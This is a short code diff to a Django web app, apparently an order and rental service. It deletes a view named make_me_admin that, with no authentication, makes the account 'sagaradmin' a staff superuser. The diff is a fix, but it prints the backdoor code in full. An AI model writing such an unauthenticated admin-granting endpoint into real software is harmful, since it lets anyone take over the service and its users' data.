@@ -1043,17 +1043,6 @@ class VerifyHandoverOTPView(generics.GenericAPIView):
         except (Order.DoesNotExist, RentalOrder.DoesNotExist):
             return Response({"error": "Order not found."}, status=status.HTTP_404_NOT_FOUND)
 
-from django.http import HttpResponse
-def make_me_admin(request):
-    try:
-        u = User.objects.get(username='sagaradmin')
-        u.is_staff = True
-        u.is_superuser = True
-        u.save()
-        return HttpResponse('Success! sagaradmin is now an admin. You can log in.')
-    except Exception as e:
-        return HttpResponse(f'Error: {e}')
-
 from .models import Dispute
 
 class RaiseDisputeView(generics.GenericAPIView):
